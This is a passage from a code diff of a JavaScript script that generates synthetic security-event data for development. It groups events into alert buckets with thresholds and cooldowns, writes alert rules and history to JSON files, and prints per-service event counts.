+    const key = `${b}\0${rule.groupBy ? e[rule.groupBy] : ""}`
+    buckets.set(key, (buckets.get(key) ?? 0) + 1)
+  }
+  const lastFired = new Map()
+  const fired = [...buckets.entries()]
+    .map(([k, count]) => ({ b: Number(k.split("\0")[0]), group: k.split("\0")[1], count }))
+    .filter((x) => x.count >= rule.threshold)
+    .sort((x, y) => x.b - y.b)
+  for (const f of fired) {
+    if (f.b + win - (lastFired.get(f.group) ?? -Infinity) < rule.cooldownMinutes * 60_000) continue
+    lastFired.set(f.group, f.b + win)
+    history.push({
+      id: `${hex(8)}${hex(4)}`,
+      at: iso(Math.min(f.b + win, NOW - 30_000)),
+      ruleId: rule.id, ruleName: rule.name, severity: rule.severity, window: rule.window,
+      thresholdOp: rule.thresholdOp, threshold: rule.threshold, groupBy: rule.groupBy,
+      groups: [{ key: f.group, count: f.count }],
+      deliveries: [],
+    })
+  }
+}
+history.sort((x, y) => (x.at < y.at ? 1 : -1))
+writeFile("data/alerts.json", JSON.stringify({ rules: RULES, channels: [] }, null, 2))
+writeFile("data/alert-history.json", JSON.stringify(history.slice(0, 500)))
+
+const perService = {}
+for (const e of live) perService[e.Description] = (perService[e.Description] ?? 0) + 1
+console.log(`dev-data: ${live.length} events from ${actors.length} attackers -> ${OUT}`)
+console.log(`  live log ${current.length}, rotated .1 ${middle.length}, rotated .2.gz ${older.length}`)
+console.log(`  alert history ${Math.min(history.length, 500)} entries`)
+for (const [k, v] of Object.entries(perService).sort((a, b) => b[1] - a[1])) console.log(`  ${String(v).padStart(6)}  ${k}`)
